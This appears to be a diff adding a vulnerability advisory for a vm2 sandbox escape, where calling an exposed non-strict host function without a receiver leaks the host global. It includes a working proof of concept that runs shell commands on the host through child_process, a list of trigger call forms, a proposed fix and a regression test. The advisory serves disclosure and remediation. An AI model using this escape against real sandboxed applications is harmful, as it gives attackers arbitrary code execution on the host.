@@ -1,0 +1,135 @@
+vm2: Sandbox escape to host RCE via nullish this-receiver on non-strict host function
+
+**Affected:** vm2 3.11.8 (fork), Node.js 26
+**Impact:** Full host code execution from sandboxed script
+**Requires:** the embedder exposes a non-strict (sloppy-mode) host function to the sandbox
+
+## Summary
+
+If the host exposes an ordinary function into the sandbox and sandboxed code calls it without a receiver, V8 binds `this` to the host's global object. vm2 passes that global straight back, so the sandbox can read `this.process` and run arbitrary commands on the host.
+
+Exposing functions is vm2's normal use case, so this breaks the sandbox's core guarantee.
+
+## Root cause
+
+`lib/bridge.js`, the `apply` trap on `BaseHandler`:
+
+```js
+context = otherFromThis(context);              // ~L2273: nullish stays nullish
+...
+ret = otherReflectApply(object, context, args); // ~L2299: host fn invoked with this = undefined
+```
+
+`otherFromThis` / `thisFromOtherWithFactory` have no case for `undefined` (~L3221), so a missing sandbox receiver reaches the host call as `undefined`.
+
+For a **non-strict** function, V8's OrdinaryCallBindThis then substitutes the host realm's global object for `this`. The return value is wrapped and handed back, giving the sandbox a live proxy of the host global.
+
+Strict-mode and ESM functions are unaffected — their `this` stays `undefined`.
+
+## Proof of concept
+
+`poc.js`:
+
+```js
+const { VM } = require('..');
+const sandbox = { greet: function () { return this; } };
+const out = new VM({ sandbox }).run(`
+  const hostGlobal = greet();
+  hostGlobal.process.getBuiltinModule('child_process').execSync('id').toString();
+`);
+console.log(out.trim());
+```
+
+```
+$ node pentest/poc.js
+uid=501(raj) gid=20(staff) groups=20(staff),...
+```
+
+The command runs on the host.
+
+## Trigger shapes
+
+Any call that leaves the receiver nullish leaks the global:
+
+```js
+greet()                          // bare call
+const g = obj.method; g()        // detached method
+greet.call()                     // no receiver
+greet.apply(undefined, [])
+Reflect.apply(greet, undefined, [])
+greet.bind()()
+(0, greet)()
+```
+
+A normal method call (`obj.method()`) keeps its receiver and is safe.
+
+## Fix
+
+In the `apply` trap, when the call comes from the sandbox and the receiver is nullish, pass a cached host-realm null-prototype object instead of `undefined`, so the host function never sees the real global. Peel one layer of `call` / `apply` / `bind` / `Reflect.apply` first, matching the existing indirection handling in the same trap. As defense in depth, capture the host global at bridge init and refuse to wrap it on the way out.
+
+Regression test: `pentest/regression-this-receiver.test.js` (fails before the fix, passes after).
+
+### regression-this-receiver.test.js
+
+```js
+// Regression for F1: non-strict host-fn nullish-receiver host-global leak.
+// NOTE: host helper fns MUST be non-strict (sloppy CJS). Strict/ESM host fns are safe.
+// Standalone: `node pentest/regression-this-receiver.test.js` -> FAILS on vulnerable tree, PASSES after fix.
+const assert = require('assert');
+const {VM, NodeVM} = require('/Users/raj/vm2');
+const {helper, api} = require('./sloppy-helpers');   // sloppy-mode host functions
+
+const forms = [
+  ['bare call',        'helper()'],
+  ['detached method',  '(function(){var m=api.m; return m();})()'],
+  ['Function#call',    'helper.call()'],
+  ['Function#apply',   'helper.apply(undefined,[])'],
+  ['Reflect.apply',    'Reflect.apply(helper,undefined,[])'],
+  ['Function#bind',    'helper.bind()()'],
+  ['comma expr',       '(0,helper)()'],
+];
+const probe = (expr)=>`(function(){ var g=${expr};
+  try{ return !!(g && g.process && g.process.getBuiltinModule); }catch(e){ return false; } })()`;
+
+let fails=0;
+function check(label, run){
+  for (const [name, expr] of forms){
+    let leaked; try{ leaked = run(probe(expr)); }catch(e){ leaked='THREW:'+e.message.slice(0,40); }
+    const ok = leaked === false;
+    if(!ok){ fails++; console.log(`  [LEAK] ${label} / ${name} -> ${leaked}`); }
+  }
+  console.log(ok(label));
+  function ok(l){ return `${l}: ${forms.length} forms checked`; }
+}
+check('VM',     (c)=>new VM({sandbox:{helper,api}}).run(c));
+check('NodeVM', (c)=>new NodeVM({sandbox:{helper,api}}).run('module.exports='+c,'x.js'));
+console.log(fails===0 ? 'ALL PASS (fixed)' : `VULNERABLE: ${fails} leak(s)`);
+process.exit(fails===0?0:1);
+```
+
+
+### PoC
+
+```js
+// vm2 sandbox escape -> host RCE (v3.11.8, Node 26)
+// A sloppy-mode host function exposed to the sandbox leaks the host global
+// through its `this` when called with no receiver.
+//
+//   node pentest/poc.js
+
+const { VM } = require('..');
+
+// Whatever the embedder exposes. Any ordinary (non-strict) function will do;
+// this one just hands back `this`, like a thousand builder/fluent helpers.
+const sandbox = {
+  greet: function () { return this; }
+};
+
+const escape = new VM({ sandbox }).run(`
+  const hostGlobal = greet();                 // called bare -> this === host global
+  const cp = hostGlobal.process.getBuiltinModule('child_process');
+  cp.execSync('id').toString();
+`);
+
+console.log(escape.trim());                    // -> uid=... from the HOST, not the sandbox
+```
